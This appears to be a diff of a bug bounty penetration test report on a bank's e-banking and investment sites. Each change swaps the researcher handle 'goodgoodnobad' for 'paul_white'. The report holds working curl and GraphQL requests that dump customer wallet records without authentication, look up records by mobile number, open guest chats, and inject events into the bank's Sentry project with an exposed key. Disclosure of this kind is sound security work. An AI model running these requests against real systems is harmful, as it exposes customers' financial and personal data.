@@ -1,6 +1,6 @@
 # Ghazanfar Bank — Master Penetration Test Report
 **Target:** ebanking.ghazanfarbank.com / *.ghazanfarbank.com  
-**Platform:** HackerOne (handle: `goodgoodnobad`)  
+**Platform:** HackerOne (handle: `paul_white`)  
 **Engagement Dates:** 2026-12-11 / 2026-12-12  
 **Status:** ACTIVE — ongoing  
 **Classification:** CONFIDENTIAL — HackerOne only
@@ -84,14 +84,14 @@ The endpoint also accepts `mobileNumber` as a targeted lookup oracle — returns
 ```bash
 # Full dump — all 910 records, no auth
 curl -si --cacert /root/.ccr/ca-bundle.crt \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   "https://ebanking.ghazanfarbank.com/digx/cz/v1/wallets?locale=en"
 # HTTP/1.1 200 OK | Content-Length: 534,450 bytes
 # {"walletDTOList":[...910 records...], "moreResultPresent":false}
 
 # Targeted lookup by mobile number
 curl -si --cacert /root/.ccr/ca-bundle.crt \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   "https://ebanking.ghazanfarbank.com/digx/cz/v1/wallets?mobileNumber=93796754954&locale=en"
 # HTTP/1.1 200 OK — returns single full record for that mobile number
 ```
@@ -138,6 +138,7 @@ curl -si --cacert /root/.ccr/ca-bundle.crt \
 
 # Custom zone — fake token makes NO difference (auth never ran):
 curl -si --cacert /root/.ccr/ca-bundle.crt \
+  -H "X-HackerOne-Handle: paul_white" \
   -H "Authorization: Bearer faketoken12345" \
   "https://ebanking.ghazanfarbank.com/digx/cz/v1/balance?accountId=I119520000418&locale=en"
 # HTTP/1.1 500 — {"code":"DIGX_CO_0003"} — same as no token
@@ -371,21 +372,21 @@ invest.v360.kg, https://unity.geekoinvest.kz
 ```bash
 # Full introspection — no auth
 curl -s --cacert /root/.ccr/ca-bundle.crt -X POST -H "Content-Type: application/json" \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   -d '{"query":"{ __schema { types { name } } }"}' \
   "https://invest.ghazanfarbank.com/graphql/query"
 # HTTP 200 — returns all type names from 1.5MB schema
 
 # Platform broker list — no auth
 curl -s --cacert /root/.ccr/ca-bundle.crt -X POST -H "Content-Type: application/json" \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   -d '{"query":"{ BrokerSettingsOps { getBrokersDomain } }"}' \
   "https://invest.ghazanfarbank.com/graphql/query"
 # HTTP 200 — 36 broker domains returned
 
 # Trading status — no auth
 curl -s --cacert /root/.ccr/ca-bundle.crt -X POST -H "Content-Type: application/json" \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   -d '{"query":"{ UtilOps { platformRuntimeStatus { tradingMode } } }"}' \
   "https://invest.ghazanfarbank.com/graphql/query"
 # {"data":{"UtilOps":{"platformRuntimeStatus":{"tradingMode":"ACTIVE"}}}}
@@ -429,7 +430,7 @@ Chat IDs are strictly sequential integers (confirmed: 6548, 6549, 6550, 6551 fro
 ```bash
 # Create guest chat session — no auth required
 curl -s --cacert /root/.ccr/ca-bundle.crt -X POST -H "Content-Type: application/json" \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   -d '{"query":"mutation { GuestChatOps { startGuestChat(request: { brokerId: 13792, title: \"test\", content: \"test\" }) { token chat { id } } } }"}' \
   "https://invest.ghazanfarbank.com/graphql/query"
 # {"data":{"GuestChatOps":{"startGuestChat":{"token":"<JWT>","chat":{"id":"Qw...6548"}}}}}
@@ -642,7 +643,7 @@ The Ghazanfar Invest trading platform (`invest.ghazanfarbank.com`) ships a Sentr
 ```bash
 # Inject event into Ghazanfar's Sentry project — no auth required
 curl -s --cacert /root/.ccr/ca-bundle.crt \
-  -H "X-HackerOne-Handle: goodgoodnobad" \
+  -H "X-HackerOne-Handle: paul_white" \
   -H "Content-Type: application/json" \
   -X POST \
   "https://sentry.io/api/1180335/store/?sentry_key=8aab937f87fb409a94fe10a4cf4265f8&sentry_version=7" \
@@ -651,8 +652,8 @@ curl -s --cacert /root/.ccr/ca-bundle.crt \
     "timestamp": "2026-12-13T18:30:00",
     "platform": "javascript",
     "level": "error",
-    "message": "[SECURITY_TEST] HackerOne goodgoodnobad — Sentry DSN exposed in public JS bundle.",
-    "tags": {"security_test": "true", "researcher": "goodgoodnobad"}
+    "message": "[SECURITY_TEST] HackerOne paul_white — Sentry DSN exposed in public JS bundle.",
+    "tags": {"security_test": "true", "researcher": "paul_white"}
   }'
 # Response: {"id":"892ff67616e84eb08a88a83d063e27f4"} — event accepted
 ```
